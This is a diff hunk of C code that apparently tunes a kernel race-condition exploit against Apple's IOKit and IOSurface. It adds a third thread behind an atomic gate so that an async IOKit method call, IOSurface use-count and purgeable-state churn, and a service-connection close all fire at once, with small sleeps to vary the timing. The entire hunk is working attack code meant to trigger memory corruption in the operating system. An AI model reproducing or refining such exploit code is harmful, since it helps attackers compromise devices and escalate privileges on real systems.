@@ -470,17 +470,29 @@
                                 dispatch_group_async(rGrp, rQ, ^{
                                     uint64_t rRef[2] = { 0x4b50373500000001ULL + (uint64_t)ri, 0 };
                                     uint64_t rIn[3] = { 0x3344556677889900ULL + (uint64_t)ri, (uint64_t)bSid, 0x2ULL };
-                                    atomic_store_explicit(&gate, 1, memory_order_release);
-                                    while (atomic_load_explicit(&gate, memory_order_acquire) < 2) {
+                                    atomic_fetch_add_explicit(&gate, 1, memory_order_release);
+                                    while (atomic_load_explicit(&gate, memory_order_acquire) < 3) {
                                     }
                                     if ((ri & 3) == 1) usleep(1);
                                     thAddKr = io->callAsyncStructMethod ?
                                         io->callAsyncStructMethod(rConn, 17, raceWake, rRef, 2, rIn, sizeof(rIn), NULL, NULL) :
                                         io->callAsyncMethod(rConn, 17, raceWake, rRef, 2, NULL, 0, rIn, sizeof(rIn), NULL, NULL, NULL, NULL);
                                 });
-                                while (atomic_load_explicit(&gate, memory_order_acquire) < 1) {
+                                dispatch_group_async(rGrp, rQ, ^{
+                                    atomic_fetch_add_explicit(&gate, 1, memory_order_release);
+                                    while (atomic_load_explicit(&gate, memory_order_acquire) < 3) {
+                                    }
+                                    if (probeSurfB) {
+                                        uint32_t tOldP = 0;
+                                        IOSurfaceIncrementUseCount(probeSurfB);
+                                        IOSurfaceDecrementUseCount(probeSurfB);
+                                        IOSurfaceSetPurgeable(probeSurfB, kIOSurfacePurgeableVolatile, &tOldP);
+                                        IOSurfaceSetPurgeable(probeSurfB, kIOSurfacePurgeableNonVolatile, &tOldP);
+                                    }
+                                });
+                                while (atomic_load_explicit(&gate, memory_order_acquire) < 2) {
                                 }
-                                atomic_store_explicit(&gate, 2, memory_order_release);
+                                atomic_store_explicit(&gate, 3, memory_order_release);
                                 if ((ri & 3) == 2) usleep(1);
                                 if ((ri & 3) == 3) usleep(3);
                                 io->serviceClose(rConn);
